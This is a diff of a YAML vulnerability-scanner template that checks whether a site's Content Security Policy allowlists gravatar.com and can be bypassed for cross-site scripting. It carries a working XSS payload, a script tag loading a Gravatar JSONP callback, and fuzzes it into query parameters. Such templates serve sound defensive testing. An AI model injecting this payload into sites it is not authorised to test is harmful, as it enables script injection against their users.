@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,gravatar-secure,vuln
 
+  description: A Content Security Policy (CSP) on this system can be bypassed through Gravatar, making it vulnerable to malicious script injection (XSS). This could compromise user data or website integrity. The IT team should review and update the CSP configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "gravatar.com"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "gravatar.com"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: gravatar_secure_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: gravatar_secure_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://secure.gravatar.com/930fc2e7cd239606c398bff5b5fc12e7.json?callback=alert"></script>'
+  payloads:
+    injection:
+    - '<script src="https://secure.gravatar.com/930fc2e7cd239606c398bff5b5fc12e7.json?callback=alert"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "gravatar_secure_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "gravatar_secure_csp_xss == true"
 # digest: 4a0a004730450221008b6c527559a0956f08a55a1246cf57c6e997543d7cfc333fd04bdd432c12f9a9022066b36806905f8f8b669a1098130336c7f092b26fc7965f224649f4e693492f90:922c64590222798bb761d5b6d8e72950
